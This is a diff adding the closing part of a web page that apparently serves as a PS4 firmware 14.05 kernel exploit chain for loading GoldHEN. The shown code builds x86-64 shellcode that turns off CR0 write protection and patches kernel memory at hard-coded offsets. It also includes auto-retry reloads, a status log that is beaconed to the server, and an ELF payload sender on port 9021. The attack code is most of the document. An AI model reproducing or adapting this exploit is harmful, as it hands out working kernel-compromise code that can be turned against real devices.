+                                                      var w5=qReadDword(base+0x1fbacan), w6=qReadDword(base+0x2fd6bcn), w7=qReadDword(base+0x629d24n), w8=qReadDword(base+0x3bf230n);
+                                                      ;
+                                                      var d1=qReadDword(base+0x1b81f3n), d2=qReadDword(base+0x1b8203n), d3=qReadDword(base+0x1b8223n), d4=qReadDword(base+0x1b8268n);
+                                                      var ma2=qReadDword(base+0x1fb638n), mb2=qReadDword(base+0x1fb63cn);
+                                                      ;
+                                                      var p29=[];
+                                                      p29.push(0x0f,0x20,0xc0);
+                                                      p29.push(0x48,0x25,0xff,0xff,0xfe,0xff);
+                                                      p29.push(0x0f,0x22,0xc0);
+                                                      var eB=function(a,v){ p29.push(0x48,0xb9); put64b(p29,a); p29.push(0xc6,0x01,v&0xff); };
+                                                      var eW=function(a,v){ p29.push(0x48,0xb9); put64b(p29,a); p29.push(0x66,0xc7,0x01,v&0xff,(v>>8)&0xff); };
+                                                      var eD=function(a,v){ p29.push(0x48,0xb9); put64b(p29,a); p29.push(0xc7,0x01,v&0xff,(v>>8)&0xff,(v>>16)&0xff,(v>>24)&0xff); };
+                                                      var eQ=function(a,v){ p29.push(0x48,0xb9); put64b(p29,a); p29.push(0x48,0xba); put64b(p29,v); p29.push(0x48,0x89,0x11); };
+                                                      eW(base+0x125db1n,0x48eb);
+                                                      eW(base+0x125df3n,0x6eb);
+                                                      eQ(base+0x125dfbn,0x4a0bf8341n);
+                                                      eW(base+0x125e0dn,0x4);
+                                                      eD(base+0x125e09n,0xd0878b49);
+                                                      eB(base+0x125e0fn,0x0);
+                                                      eD(base+0x125e16n,0xb0b78b49);
+                                                      eW(base+0x125e1an,0x4);
+                                                      eB(base+0x125e1cn,0x0);
+                                                      eD(base+0x125e2en,0x40878b49);
+                                                      eW(base+0x125e32n,0x5);
+                                                      eB(base+0x125e34n,0x0);
+                                                      eD(base+0x125e3bn,0x20b78b49);
+                                                      eW(base+0x125e3fn,0x5);
+                                                      eB(base+0x125e41n,0x0);
+                                                      eD(base+0x125e53n,0xc0bf8d49);
+                                                      eW(base+0x125e57n,0x0);
+                                                      eB(base+0x125e59n,0x0);
+                                                      eD(base+0x125e5fn,0xe0bf8d49);
+                                                      eW(base+0x125e63n,0x0);
+                                                      eB(base+0x125e65n,0x0);
+                                                      eD(base+0x125e72n,0xbf8d49);
+                                                      eW(base+0x125e76n,0x1);
+                                                      eB(base+0x125e78n,0x0);
+                                                      eD(base+0x125e7en,0x20bf8d49);
+                                                      eW(base+0x125e82n,0x1);
+                                                      eB(base+0x125e84n,0x0);
+                                                      eW(base+0x125e8fn,0x8b49);
+                                                      eB(base+0x125e91n,0xff);
+                                                      p29.push(0x48,0x0d,0x00,0x00,0x01,0x00);
+                                                      p29.push(0x0f,0x22,0xc0);
+                                                      p29.push(0x31,0xc0,0xc3);
+                                                      RW.setWindow(PAY);
+                                                      var p29o=Number(PAY-RW.base)+0x101000;
+                                                      for(var p29i=0;p29i<p29.length;p29i++) RW.view.setUint8(p29o+p29i,p29[p29i]);
+                                                      ;
+                                                      var p29r=qCallStub(STUB661,PAY+0x101000n,0n,0n,0n,0n);
+                                                      ;
+                                                      var q1=qReadDword(base+0x125db1n), q2=qReadDword(base+0x125dfbn), q3=qReadDword(base+0x125e09n), q4=qReadDword(base+0x125e8fn);
+                                                      ;
+                                                      var s11a=qReadDword(base+0x1102d80n), s11b=qReadDword(base+0x1102d88n), s11c=qReadDword(base+0x1102dacn), ab4=qReadDword(base+0xab4n);
+                                                      ;
+                                                      var q1=qReadDword(base+0x125db1n), q2=qReadDword(base+0x125dfbn), q3=qReadDword(base+0x125e09n), q4=qReadDword(base+0x125e8fn);
+                                                      ;
+                                                      var mb=[];
+                                                      mb.push(0x48,0xb9); put64b(mb,S661); mb.push(0x48,0xb8); put64b(mb,w0); mb.push(0x48,0x89,0x01);
+                                                      mb.push(0x48,0xb9); put64b(mb,S661+8n); mb.push(0x48,0xb8); put64b(mb,origCall); mb.push(0x48,0x89,0x01);
+                                                      mb.push(0x48,0xb9); put64b(mb,S661+0x28n); mb.push(0x48,0xb8); put64b(mb,w28); mb.push(0x48,0x89,0x01);
+                                                      mb.push(0x48,0xb8); put64b(mb,TF(0x1653n));
+                                                      mb.push(0x48,0x83,0xec,0x08,0xff,0xd0,0x48,0x83,0xc4,0x08,0x48,0xba); put64b(mb,PAY+0x102000n);
+                                                      mb.push(0x89,0x02,0x31,0xc0,0xc3);
+                                                      RW.setWindow(PAY);
+                                                      var mo=Number(PAY-RW.base)+0x101000;
+                                                      for(var mi=0;mi<mb.length;mi++) RW.view.setUint8(mo+mi,mb[mi]);
+                                                      ;
+                                                      var mr=qCallStub(STUB661,PAY+0x101000n,0n,0n,0n,0n);
+                                                      RW.setWindow(PAY);
+                                                      var mval=RW.view.getUint32(Number(PAY-RW.base)+0x102000,true);
+                                                      ;
+                                                    } else { ; }
+                                                  } else { ; }
+                                              } else { ; }
+                                            } else { ; }
+                                          } else { ; }
+                                        } else { ; }
+                                      } else { ; }
+                                    } else { ; }
+                                  } else { ; }
+                                  qDoSys(6, 3n, 0n, 0n, 0n, 0n);
+                                  var __rvClose=RW.read64(SCR);
+                                  ;
+                                  qDoSys(41, logFd, 0n, 0n, 0n, 0n);
+                                  var __rvDup=RW.read64(SCR);
+                                  ;
+                                  try{ window.__hold=[keep,pool,dv,srcView]; }catch(e){}
+                                  var __hb=0;
+                                  setInterval(function(){ __hb++; try{ ; }catch(e){} }, 1000);
+                                  ;
+                                  ;
+                                } else {
+                                  ;
+                                }
+                              } else {
+                                ;
+                              }
+                                                        } else {
+                              ;
+                            }
+                          })();
+                        }
+                      }
+                    } else {
+                      ;
+                      acAtt++;
+                      if(acCanRetry){ try{ sessionStorage.setItem("x1408s_try",""+acAtt); }catch(e){ acCanRetry=false; } }
+                      plog("X1408S-RETRY","attempt="+acAtt);
+                      if(acCanRetry && acAtt<5){ setTimeout(function(){ location.reload(); }, 600); }
+                    }
+                    ;
+                    return;
+                  }
+                  plog("X1408S-DONE","ok");
+                  return;
+                } else {
+                  
+                  plog("X1408S-WORKER-READY","gadget scan incomplete; skipped fire");
+                }
+              }catch(e){ plog("X1408S-WORKER-ERR",String(e)+" | "+(e&&e.stack?String(e.stack):"")); }
+            }
+            plog("X1408S-START","pg="+pg398);
+            workerProbe398();
+                      }catch(e){ plog("X1408S-RWERR",String(e)); }
+        }
+      }
+    }
+  }catch(e){ plog("X1408S-ERR", String(e)); }
+}
+
+var __started=false;
+function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
+document.getElementById("b").onclick=__go;
+// Manual start: waits for the START button click.
+
+</script>
+<script>
+(function () {
+  var logEl = document.getElementById("log");
+  var stEl = document.getElementById("hdr-st");
+  var barEl = document.getElementById("bar");
+  var fillEl = document.getElementById("fill");
+  var btn = document.getElementById("b");
+  var goldBtn = document.getElementById("btn-hen");
+  var lines = [];
+  var LOGMAX = 400;
+  var origPlog = window.plog;
+
+  function setSt(text, cls) {
+    if (!stEl) return;
+    stEl.textContent = text;
+    stEl.className = "st" + (cls ? " " + cls : "");
+  }
+  function classFor(text) {
+    if (/FAIL|ERROR|THREW|MISMATCH|WRONG|MISSING|TIMEOUT|ABORT|NOMATCH|MISS\b|SKIP|NOWIN/i.test(text)) return "bad";
+    if (/RETRY|WARN|NO WIN/i.test(text)) return "warn";
+    if (/DONE|OK|PROVEN|READY|PASS|HIT|WIN|FOUND/i.test(text)) return "ok";
+    return "";
+  }
+  function addLine(text, forceCls) {
+    lines.push(text);
+    if (lines.length > LOGMAX) lines.shift();
+    if (!logEl) return;
+    var row = document.createElement("div");
+    row.textContent = text;
+    var cls = forceCls || classFor(text);
+    if (cls) row.className = cls;
+    logEl.appendChild(row);
+    while (logEl.childNodes.length > LOGMAX) logEl.removeChild(logEl.firstChild);
+    logEl.scrollTop = logEl.scrollHeight;
+  }
+  var sentDone = false;
+  function sendTail(reason) {
+    try {
+      var txt = "KEX14 " + reason + " attempt=" + (window.__kexAttempt || 1) + "\n" + lines.join("\n") + "\n";
+      if (navigator.sendBeacon) navigator.sendBeacon("/result", txt);
+    } catch (e) {}
+  }
+  function statusFor(tag, detail) {
+    var s = tag + " " + (detail || "");
+    if (tag === "X1408S-DONE") {
+      setSt("DONE", "ok");
+      if (barEl) barEl.className = "ok";
+      if (fillEl) fillEl.style.width = "100%";
+      if (goldBtn) goldBtn.textContent = "GOLDHEN // LOADED";
+      addLine("KEX  GoldHEN launched", "ok");
+      return;
+    }
+    if (/ERR|FAIL|ABORT|MISS|NOMATCH|THREW|MISMATCH/i.test(tag + " " + s)) {
+      setSt(/RETRY|NOWIN/.test(tag) ? "RETRY" : "FAIL", "bad");
+      if (barEl) barEl.className = "bad";
+      return;
+    }
+    if (/^X1408S-(IFRAME|FONT|FACE2|S1|HIT|WARM|FREED|STR|ACC|VT|CANDS|FOUND|PRE|CF|PTR|WIN|CHAIN|BUF|OFF|PATCH1|API|TEST|JSCELL|SLOTS|VER)/.test(tag)) {
+      setSt("KERNEL", "run");
+    } else if (/^X1408S-(WORKER|MC|SCAN|RIG|G-T|WENTER|DCE|GOLDFETCH|PIVOT|MAIN)/.test(tag)) {
+      setSt("KERNEL", "run");
+    } else if (/^X1408S-/.test(tag)) {
+      setSt("RUN", "run");
+    }
+  }
+
+  window.plog = function (tag, detail) {
+    try {
+      if (origPlog) origPlog(tag, detail);
+    } catch (e) {}
+    var text = String(tag || "") + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
+    addLine(text);
+    try { statusFor(String(tag || ""), detail); } catch (e) {}
+    if (!sentDone && String(tag || "") === "X1408S-DONE") {
+      sentDone = true;
+      sendTail("DONE");
+    }
+    if (String(tag || "") === "X1408S-RETRY") sendTail("RETRY");
+  };
+
+  // Preserve the retry counter across the page's own reload.
+  try {
+    window.__kexAttempt = (parseInt(sessionStorage.getItem("x1408s_try") || "0", 10) || 0) + 1;
+  } catch (e) { window.__kexAttempt = 1; }
+
+  var m = /PlayStation/.test(navigator.userAgent || "");
+  setSt("READY", "");
+  addLine("percoswrld  //  PS4 14.05  //  GoldHEN", "dim");
+  addLine("KEX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
+  addLine("percoswrld  press ROOT to run", "dim");
+
+  if (btn) {
+    btn.addEventListener("click", function () {
+      setSt("RUN", "run");
+      addLine("KEX  ROOT pressed - wait, do not close or reload", "warn");
+    });
+  }
+  window.addEventListener("error", function (e) {
+    addLine("JS-ERR  " + (e && e.message ? e.message : "error"), "bad");
+    sendTail("JS-ERR");
+  });
+  window.addEventListener("pagehide", function () {
+    sendTail("PAGEHIDE");
+  });
+})();
+</script>
+
+<script>
+(function(){
+  var btn=document.getElementById("fan-btn");
+  if(!btn)return;
+  btn.onclick=function(){
+    var log=document.getElementById("log");
+    function line(t,c){
+      if(!log)return;
+      var d=document.createElement("div");
+      d.textContent=t;
+      if(c)d.className=c;
+      log.appendChild(d);
+      log.scrollTop=log.scrollHeight;
+    }
+    btn.disabled=true;
+    btn.textContent="LOADING...";
+    line("FAN  fetching fan_control.elf","warn");
+    fetch("fan_control.elf").then(function(r){
+      if(!r.ok)throw new Error(r.status);
+      return r.arrayBuffer();
+    }).then(function(buf){
+      line("FAN  loaded "+buf.byteLength+" bytes","ok");
+      var ip=location.hostname||"127.0.0.1";
+      line("FAN  sending to "+ip+":9021","warn");
+      var xhr=new XMLHttpRequest();
+      xhr.open("POST","http://"+ip+":9021/",true);
+      xhr.timeout=5000;
+      xhr.onload=xhr.onerror=xhr.ontimeout=function(){
+        line(xhr.status===0||xhr.status===200?"FAN  sent to 9021":"FAN  send failed","ok");
+        btn.disabled=false;
+        btn.textContent="FAN THRESHOLD";
+      };
+      try{xhr.send(buf);}catch(e){
+        line("FAN  send error","bad");
+        btn.disabled=false;
+        btn.textContent="FAN THRESHOLD";
+      }
+    }).catch(function(e){
+      line("FAN  failed: "+e,"bad");
+      btn.disabled=false;
+      btn.textContent="FAN THRESHOLD";
+    });
+  };
+})();
+</script>
+</body>
+</html>
